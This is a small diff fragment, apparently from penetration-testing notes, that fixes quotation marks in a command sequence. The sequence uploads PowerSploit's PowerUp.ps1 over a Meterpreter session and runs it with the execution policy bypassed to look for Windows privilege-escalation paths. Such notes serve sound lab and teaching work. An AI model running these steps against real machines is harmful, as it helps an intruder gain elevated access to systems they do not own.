@@ -94,7 +94,7 @@ upload /root/PowerSploit/Privesc/PowerUp.ps1 PowerUp.ps1
 shell
 
 # "PowerUp.ps1" is under "c:\Users\Admin\Downloads"
-powershell -ExecutionPolicy Bypass -Command “. .\PowerUp.ps1;Invoke-AllChecks”
+powershell -ExecutionPolicy Bypass -Command ". .\PowerUp.ps1;Invoke-AllChecks"
 
 # Revert to the Meterpreter session.
 exit
